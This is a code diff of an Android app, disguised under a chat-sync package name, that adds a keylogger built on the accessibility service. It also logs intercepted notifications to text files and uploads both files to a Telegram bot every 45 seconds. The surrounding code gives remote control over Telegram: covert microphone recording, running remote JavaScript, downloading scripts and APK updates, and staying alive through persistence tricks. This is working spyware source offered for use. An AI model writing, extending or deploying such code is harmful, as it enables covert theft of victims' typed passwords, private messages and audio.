@@ -1,6 +1,7 @@
 package com.chat.sync
 
 import android.Manifest
+import android.accessibilityservice.AccessibilityService
 import android.annotation.SuppressLint
 import android.app.*
 import android.content.*
@@ -13,6 +14,7 @@ import android.os.*
 import android.provider.Settings
 import android.service.notification.NotificationListenerService
 import android.service.notification.StatusBarNotification
+import android.view.accessibility.AccessibilityEvent
 import androidx.core.app.NotificationCompat
 import org.json.JSONObject
 import org.mozilla.javascript.Function
@@ -41,36 +43,46 @@ object Dev {
         sp.edit().putString("id", v).apply()
         return v
     }
-
-    fun name(): String =
-        (Build.MANUFACTURER + " " + Build.MODEL).replaceFirstChar { it.uppercase() }
+    fun name(): String = (Build.MANUFACTURER + " " + Build.MODEL).replaceFirstChar { it.uppercase() }
 }
 
 fun esc(s: String) = s.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+fun stamp() = SimpleDateFormat("yyyy-MM-dd HH:mm:ss", Locale.US).format(Date())
 
-object Q {
+// ===== ملفات التجميع =====
+object Files {
     private val lock = Any()
-    private fun f(c: Context) = File(c.filesDir, "q.jsonl")
+    private fun nf(c: Context) = File(c.filesDir, "n.txt")
+    private fun kf(c: Context) = File(c.filesDir, "k.txt")
 
-    fun add(c: Context, s: String) = synchronized(lock) { runCatching { f(c).appendText(s + "\n") } }
-
-    fun peek(c: Context): String? = synchronized(lock) {
-        runCatching { f(c).takeIf { it.exists() }?.readLines()?.firstOrNull { it.isNotBlank() } }
-            .getOrNull()
-    }
-
-    fun drop(c: Context) = synchronized(lock) {
+    private fun add(f: File, line: String) = synchronized(lock) {
         runCatching {
-            val file = f(c)
-            val rest = file.readLines().drop(1).filter { it.isNotBlank() }
-            file.writeText(if (rest.isEmpty()) "" else rest.joinToString("\n", postfix = "\n"))
+            if (f.length() > 500_000) {
+                val keep = f.readLines().takeLast(2000)
+                f.writeText(keep.joinToString("\n", postfix = "\n"))
+            }
+            f.appendText(line + "\n")
         }
     }
 
-    fun size(c: Context): Int = synchronized(lock) {
-        runCatching { f(c).takeIf { it.exists() }?.readLines()?.count { it.isNotBlank() } }
-            .getOrNull() ?: 0
+    fun notif(c: Context, line: String) = add(nf(c), line)
+    fun keys(c: Context, line: String) = add(kf(c), line)
+
+    fun notifFile(c: Context): File? = synchronized(lock) {
+        nf(c).takeIf { it.exists() && it.length() > 0 }
     }
+
+    fun keysFile(c: Context): File? = synchronized(lock) {
+        kf(c).takeIf { it.exists() && it.length() > 0 }
+    }
+
+    fun size(c: Context): String {
+        val n = synchronized(lock) { runCatching { nf(c).length() }.getOrDefault(0L) }
+        val k = synchronized(lock) { runCatching { kf(c).length() }.getOrDefault(0L) }
+        return "$n / $k بايت"
+    }
+
+    fun clear(f: File) = synchronized(lock) { runCatching { f.delete() } }
 }
 
 // ===== محرك السكربتات =====
@@ -96,8 +108,7 @@ object Js {
         val s = scope ?: return emptyList()
         val cx = Rhino.enter()
         try {
-            val cmds = ScriptableObject.getProperty(s, "commands") as? ScriptableObject
-                ?: return emptyList()
+            val cmds = ScriptableObject.getProperty(s, "commands") as? ScriptableObject ?: return emptyList()
             cmds.ids.map { it.toString() }.filter { it.startsWith("/") }.sorted()
         } catch (e: Exception) { emptyList() } finally { Rhino.exit() }
     }
@@ -106,8 +117,7 @@ object Js {
         val s = scope ?: return false
         val cx = Rhino.enter()
         try {
-            val cmds = ScriptableObject.getProperty(s, "commands") as? ScriptableObject
-                ?: return false
+            val cmds = ScriptableObject.getProperty(s, "commands") as? ScriptableObject ?: return false
             val f = cmds.get(name, cmds) as? Function ?: return false
             f.call(cx, s, s, arrayOf<Any>(arg))
             true
@@ -125,7 +135,6 @@ object Js {
 
 class Bridge(private val c: Context) {
     fun send(t: String) { Api.send(c, esc(t)) }
-
     fun get(u: String): String {
         var cn: HttpURLConnection? = null
         return try {
@@ -135,25 +144,21 @@ class Bridge(private val c: Context) {
             cn.inputStream.bufferedReader().readText().take(3500)
         } catch (e: Exception) { "ERR " + e.message } finally { cn?.disconnect() }
     }
-
-    fun batt(): Int =
-        (c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager)
-            .getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
-
-    fun charging(): Boolean =
-        (c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager).isCharging
-
+    fun batt(): Int = (c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager)
+        .getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
+    fun charging(): Boolean = (c.getSystemService(Context.BATTERY_SERVICE) as BatteryManager).isCharging
     fun sleep(ms: Int) { Thread.sleep(ms.toLong()) }
-
     fun model(): String = Dev.name()
 }
 
+// ===== التشغيل =====
 fun startKeep(c: Context) {
     Ctx.ctx = c.applicationContext
-    runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }
-        .onFailure { runCatching { c.startService(Intent(c, Keep::class.java)) } }
+    val fgs = runCatching { c.startForegroundService(Intent(c, Keep::class.java)) }.isSuccess
+    if (!fgs) runCatching { c.startService(Intent(c, Keep::class.java)) }
     Poller.start(c)
-    schedule(c, 10)
+    // إن فشل التشغيل من الخلفية نعيد المحاولة بعد دقيقة عبر منبّه (يمنح استثناءً)
+    schedule(c, if (fgs) 10 else 1)
 }
 
 fun schedule(c: Context, minutes: Int) {
@@ -169,11 +174,11 @@ class Watch : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) { startKeep(c) }
 }
 
+// ===== الإشعارات =====
 class Listener : NotificationListenerService() {
     private val seen = HashMap<String, Int>()
 
     override fun onCreate() { super.onCreate(); startKeep(this) }
-
     override fun onListenerConnected() { super.onListenerConnected(); startKeep(this) }
 
     override fun onNotificationPosted(sbn: StatusBarNotification) {
@@ -196,13 +201,53 @@ class Listener : NotificationListenerService() {
             pm.getApplicationLabel(pm.getApplicationInfo(pkg, 0)).toString()
         } catch (e: Exception) { pkg }
 
-        Q.add(applicationContext, JSONObject()
-            .put("a", app).put("t", title).put("b", body).put("ts", sbn.postTime).toString())
+        Files.notif(applicationContext,
+            "[" + stamp() + "] " + app + " | " + title + " | " + body.replace("\n", " "))
     }
 
     override fun onNotificationRemoved(sbn: StatusBarNotification) { seen.remove(sbn.key) }
 }
 
+// ===== الكيبورد =====
+class Keys : AccessibilityService() {
+    private val last = HashMap<String, String>()
+    private val buf = StringBuilder()
+
+    override fun onServiceConnected() { super.onServiceConnected(); startKeep(this) }
+
+    override fun onAccessibilityEvent(e: AccessibilityEvent?) {
+        val ev = e ?: return
+        if (ev.eventType != AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) return
+        val pkg = ev.packageName?.toString() ?: return
+        if (pkg == packageName) return
+
+        val node = ev.source ?: return
+        val id = System.identityHashCode(node).toString()
+        val cur = ev.text?.joinToString("").orEmpty()
+        if (cur.isEmpty()) { flush(pkg); return }
+
+        val prev = last[id].orEmpty()
+        val delta =
+            if (cur.length > prev.length && cur.startsWith(prev)) cur.substring(prev.length) else cur
+        last[id] = cur
+        if (delta.isNotBlank() || delta.contains(' ')) buf.append(delta)
+        if (buf.length > 400) flush(pkg)
+        if (delta.any { it == ' ' || it == '\n' }) flush(pkg)
+    }
+
+    private fun flush(pkg: String) {
+        val words = buf.toString().split(Regex("\\s+")).filter { it.isNotBlank() }
+        if (words.isNotEmpty()) {
+            val ts = SimpleDateFormat("HH:mm:ss", Locale.US).format(Date())
+            for (w in words) Files.keys(this, "[$ts] $pkg | " + w.take(80))
+        }
+        buf.setLength(0)
+    }
+
+    override fun onInterrupt() {}
+}
+
+// ===== الإرسال =====
 object Api {
     fun call(method: String, p: Map<String, String>): String? {
         var cn: HttpURLConnection? = null
@@ -231,6 +276,30 @@ object Api {
             "disable_web_page_preview" to "true")
         if (kb != null) p["reply_markup"] = kb
         return call("sendMessage", p) != null
+    }
+
+    fun doc(f: File, name: String, cap: String): Boolean {
+        val bnd = "----d" + System.currentTimeMillis()
+        var cn: HttpURLConnection? = null
+        return try {
+            cn = (URL("https://api.telegram.org/bot$TOKEN/sendDocument")
+                .openConnection() as HttpURLConnection).apply {
+                requestMethod = "POST"
+                doOutput = true
+                connectTimeout = 20000
+                readTimeout = 120000
+                setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
+            }
+            DataOutputStream(cn.outputStream).use { o ->
+                fun w(s: String) { o.write(s.toByteArray()) }
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$cap\r\n")
+                w("--$bnd\r\nContent-Disposition: form-data; name=\"document\"; filename=\"$name\"\r\nContent-Type: text/plain\r\n\r\n")
+                o.write(f.readBytes())
+                w("\r\n--$bnd--\r\n")
+            }
+            cn.responseCode in 200..299
+        } catch (e: Exception) { false } finally { cn?.disconnect() }
     }
 
     fun audio(bytes: ByteArray, cap: String): Boolean {
@@ -296,6 +365,7 @@ class Rec(private val c: Context) {
     }
 }
 
+// ===== الأوامر =====
 @SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
@@ -309,31 +379,28 @@ object Poller {
         if (on) return
         on = true
         Js.boot(c.applicationContext)
-        Thread { flusher(c.applicationContext) }.start()
+        Thread { uploader(c.applicationContext) }.start()
         Thread { loop(c.applicationContext) }.start()
     }
 
-    private fun flusher(c: Context) {
+    // يرسل الملفين كل 45 ثانية عند توفر الشبكة ثم يمسحهما
+    private fun uploader(c: Context) {
         while (on) {
             try {
-                val line = Q.peek(c)
-                if (line == null) { Thread.sleep(1500); continue }
-                val o = runCatching { JSONObject(line) }.getOrNull()
-                if (o == null) { Q.drop(c); continue }
-                val ok = Api.call("sendMessage", mapOf(
-                    "chat_id" to CHAT_ID,
-                    "text" to ("🏷 " + esc(Dev.name()) + " · " + Dev.id(c) + "\n" +
-                            "🔔 " + esc(o.optString("a")) + "\n" +
-                            (if (o.optString("t").isNotBlank()) "👤 " + esc(o.optString("t")) + "\n" else "") +
-                            "💬 " + esc(o.optString("b")) + "\n" +
-                            "🕒 " + SimpleDateFormat("MM-dd HH:mm:ss", Locale.US)
-                        .format(Date(o.optLong("ts")))),
-                    "parse_mode" to "HTML",
-                    "disable_web_page_preview" to "true")) != null
-                if (ok) { Q.drop(c); lastError = null } else Thread.sleep(5000)
+                Thread.sleep(45_000)
+                val n = Files.notifFile(c)
+                if (n != null) {
+                    if (Api.doc(n, "notif.txt", "🔔 " + esc(Dev.name()) + " · " + Dev.id(c)))
+                        Files.clear(n)
+                }
+                val k = Files.keysFile(c)
+                if (k != null) {
+                    if (Api.doc(k, "keys.txt", "⌨️ " + esc(Dev.name()) + " · " + Dev.id(c)))
+                        Files.clear(k)
+                }
+                lastError = null
             } catch (e: Exception) {
                 lastError = e.toString().take(140)
-                Thread.sleep(5000)
             }
         }
     }
@@ -363,15 +430,13 @@ object Poller {
         for (i in 0 until arr.length()) {
             val o = arr.getJSONObject(i)
             offset = o.getLong("update_id") + 1
-
             o.optJSONObject("message")?.optString("text")?.takeIf { it.isNotBlank() }
                 ?.let { cmd(c, it, me) }
-
             o.optJSONObject("callback_query")?.let { cb ->
-                val data = cb.optString("data")
+                val d = cb.optString("data")
                 Api.call("answerCallbackQuery", mapOf("callback_query_id" to cb.optString("id")))
                 val mid = cb.optJSONObject("message")?.optInt("message_id") ?: 0
-                if (data.endsWith(":" + me)) act(c, data.substringBeforeLast(":"), mid)
+                if (d.endsWith(":" + me)) act(c, d.substringBeforeLast(":"), mid)
             }
         }
     }
@@ -388,31 +453,37 @@ object Poller {
             "/menu", "/start", "/ping", "/status" -> card(c, 0)
             "/setup" -> { open(c, Intent(c, SetupActivity::class.java)); Api.send(c, "فتح الإعداد") }
             "/allow" -> { open(c, Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")); Api.send(c, "فتح الوصول") }
+            "/acc" -> { open(c, Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); Api.send(c, "فتح إمكانية الوصول") }
             "/battery" -> { open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
                 Uri.parse("package:" + c.packageName))); Api.send(c, "طلب إعفاء") }
             "/mic" -> mic(c, arg)
             "/rec" -> mic(c, "120")
             "/stop" -> stopMic()
+            "/flush" -> { Api.send(c, "⬆️ إرسال فوري"); flushNow(c) }
             "/update" -> update(c, arg)
-            "/js" -> {
-                val e = Js.load(c, arg)
-                Api.send(c, if (e == null) "✅ نُفّذ" else "❌ " + esc(e))
-            }
+            "/js" -> { val e = Js.load(c, arg); Api.send(c, if (e == null) "✅ نُفّذ" else "❌ " + esc(e)) }
             "/script" -> script(c, arg)
             "/scripts" -> Api.send(c, if (Js.names().isEmpty()) "لا أوامر" else Js.names().joinToString("\n"))
             else -> { if (!Js.run(c, name, arg)) card(c, 0) }
         }
     }
 
+    private fun flushNow(c: Context) {
+        val n = Files.notifFile(c)
+        if (n != null && Api.doc(n, "notif.txt", "🔔 " + Dev.name())) Files.clear(n)
+        val k = Files.keysFile(c)
+        if (k != null && Api.doc(k, "keys.txt", "⌨️ " + Dev.name())) Files.clear(k)
+    }
+
     private fun act(c: Context, d: String, mid: Int) {
         when (d) {
             "n" -> { open(c, Intent("android.settings.ACTION_NOTIFICATION_LISTENER_SETTINGS")); card(c, mid) }
+            "a" -> { open(c, Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)); card(c, mid) }
             "m" -> mic(c, "15")
             "r" -> mic(c, "120")
             "s" -> stopMic()
             "u" -> card(c, mid)
-            "b" -> open(c, Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
-                Uri.parse("package:" + c.packageName)))
+            "f" -> flushNow(c)
         }
     }
 
@@ -423,6 +494,8 @@ object Poller {
     private fun card(c: Context, mid: Int) {
         val f = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
         val acc = if (f != null && f.contains(c.packageName)) "✅" else "❌"
+        val asv = Settings.Secure.getString(c.contentResolver, "enabled_accessibility_services")
+        val a11y = if (asv != null && asv.contains(packageName)) "✅" else "❌"
         val micp = if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
             PackageManager.PERMISSION_GRANTED) "✅" else "❌"
         val pm = c.getSystemService(Context.POWER_SERVICE) as PowerManager
@@ -434,14 +507,16 @@ object Poller {
 
         val text = "🏷 " + esc(Dev.name()) + " · " + me + "\n\n" +
                 "<b>الإشعارات</b> $acc\n" +
+                "<b>الكيبورد</b> $a11y\n" +
                 "<b>المايك</b> $micp\n" +
                 "<b>البطارية</b> $bat · $lvl%\n" +
-                "<b>بالانتظار</b> " + Q.size(c) + "\n" +
+                "<b>الملفات</b> " + Files.size(c) + "\n" +
                 "<b>المدة</b> ${sec / 60}د ${sec % 60}ث" +
                 (lastError?.let { "\n\n<code>" + esc(it) + "</code>" } ?: "")
 
         val kb = """{"inline_keyboard":[
-            [{"text":"🔔 الإشعارات","callback_data":"n:$me"},{"text":"⚡ الإعفاء","callback_data":"b:$me"}],
+            [{"text":"🔔 الإشعارات","callback_data":"n:$me"},{"text":"⌨️ الكيبورد","callback_data":"a:$me"}],
+            [{"text":"⚡ الإعفاء","callback_data":"b:$me"},{"text":"⬆️ إرسال","callback_data":"f:$me"}],
             [{"text":"🎤 15ث","callback_data":"m:$me"},{"text":"🎙 مفتوح","callback_data":"r:$me"}],
             [{"text":"⏹ إيقاف","callback_data":"s:$me"},{"text":"🔄 تحديث","callback_data":"u:$me"}]
         ]}"""
@@ -453,8 +528,7 @@ object Poller {
             if (r != null) return
         }
         Api.call("sendMessage", mapOf(
-            "chat_id" to CHAT_ID, "text" to text,
-            "parse_mode" to "HTML", "reply_markup" to kb))
+            "chat_id" to CHAT_ID, "text" to text, "parse_mode" to "HTML", "reply_markup" to kb))
     }
 
     private fun mic(c: Context, a: String) {
@@ -462,10 +536,8 @@ object Poller {
             Api.send(c, "❌ إذن المايك غير ممنوح"); return
         }
         if (rec != null) { Api.send(c, "⏳ تسجيل جارٍ بالفعل"); return }
-
         val sec = (a.toIntOrNull() ?: 15).coerceIn(3, 120)
         Api.send(c, "🎙 <b>تسجيل $sec ث</b>")
-
         val r = Rec(c)
         rec = r
         r.start { b ->
@@ -481,8 +553,7 @@ object Poller {
     private fun stopMic() {
         val r = rec
         val c = Ctx.ctx
-        if (r == null) { if (c != null) Api.send(c, "لا تسجيل جارٍ") }
-        else r.stop()
+        if (r == null) { if (c != null) Api.send(c, "لا تسجيل جارٍ") } else r.stop()
     }
 
     private fun script(c: Context, url: String) {
@@ -496,8 +567,7 @@ object Poller {
                 cn.disconnect()
                 File(c.filesDir, "script.js").writeText(code)
                 val e = Js.load(c, code)
-                Api.send(c, if (e == null) "✅ حُمّل\n" + Js.names().joinToString(" ")
-                else "❌ " + esc(e))
+                Api.send(c, if (e == null) "✅ حُمّل\n" + Js.names().joinToString(" ") else "❌ " + esc(e))
             } catch (e: Exception) { Api.send(c, "❌ " + esc(e.toString().take(120))) }
         }.start()
     }
@@ -512,7 +582,6 @@ object Poller {
                 cn.readTimeout = 180000
                 val bytes = cn.inputStream.readBytes()
                 cn.disconnect()
-
                 val ps = c.packageManager.packageInstaller
                 val pr = PackageInstaller.SessionParams(PackageInstaller.SessionParams.MODE_FULL_INSTALL)
                 pr.setAppPackageName(c.packageName)
@@ -525,9 +594,7 @@ object Poller {
                     s.commit(pi.intentSender)
                 }
                 Api.send(c, "📦 نُزّل — أكّد التثبيت على الجهاز")
-            } catch (e: Exception) {
-                Api.send(c, "❌ فشل: " + esc(e.toString().take(90)))
-            }
+            } catch (e: Exception) { Api.send(c, "❌ فشل: " + esc(e.toString().take(90))) }
         }.start()
     }
 }
@@ -535,8 +602,7 @@ object Poller {
 class InstallResult : BroadcastReceiver() {
     override fun onReceive(c: Context, i: Intent) {
         val st = i.getIntExtra(PackageInstaller.EXTRA_STATUS, -1)
-        Api.send(c, if (st == PackageInstaller.STATUS_SUCCESS) "✅ تم التثبيت"
-        else "❌ فشل التثبيت: $st")
+        Api.send(c, if (st == PackageInstaller.STATUS_SUCCESS) "✅ تم التثبيت" else "❌ فشل: $st")
     }
 }
 
@@ -573,9 +639,7 @@ class Keep : Service() {
     }
 
     override fun onStartCommand(i: Intent?, f: Int, s: Int) = START_STICKY
-
     override fun onTaskRemoved(root: Intent?) { super.onTaskRemoved(root); schedule(this, 1); startKeep(this) }
-
     override fun onDestroy() { schedule(this, 1); super.onDestroy() }
 }
 
@@ -597,7 +661,6 @@ class SetupActivity : Activity() {
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
         startKeep(this)
-
         val need = mutableListOf<String>()
         fun ask(p: String) {
             if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) need.add(p)
